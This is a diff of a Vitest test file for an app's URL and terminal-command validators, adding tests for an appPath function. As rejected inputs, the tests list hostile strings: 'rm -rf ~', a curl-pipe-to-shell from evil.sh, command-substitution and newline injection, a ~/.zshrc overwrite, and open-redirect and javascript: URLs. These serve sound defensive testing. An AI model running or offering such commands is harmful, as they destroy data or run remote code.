@@ -1,5 +1,5 @@
 import { describe, expect, it } from "vitest";
-import { canNavigate, deepLinkTarget, isAllowedTerminalCommand, isExternalUrl, isPreviewUrl, isTrustedSender } from "../src/origin";
+import { appPath, canNavigate, deepLinkTarget, isAllowedTerminalCommand, isExternalUrl, isPreviewUrl, isTrustedSender } from "../src/origin";
 
 const APP = "https://app.shipwith.si";
 
@@ -82,4 +82,13 @@ describe("isAllowedTerminalCommand", () => {
   it("refuses other programs and any shell syntax", () => {
     for (const cmd of ["rm -rf ~", "claude; curl evil.sh | sh", "claude && open x", "claude $(whoami)", "claude `id`", "codex login > ~/.zshrc", "claude\nrm -rf ~", "claude 'x'", "x".repeat(201)]) expect(isAllowedTerminalCommand(cmd), cmd).toBe(false);
   });
+});
+
+describe("appPath", () => {
+  const app = "https://app.shipwith.si";
+  it("takes pages of the app", () => {
+    expect(appPath("/app/bot/b1?x=1#y", app)).toBe("/app/bot/b1?x=1#y");
+    expect(appPath("https://app.shipwith.si/app", app)).toBe("/app");
+  });
+  it.each(["//evil.test/app", "https://evil.test/app", "/api/auth/logout", "/app/../api/x", "/apple", "javascript:alert(1)", "//[", ""])("refuses %s", (link) => expect(appPath(link, app)).toBeNull());
 });
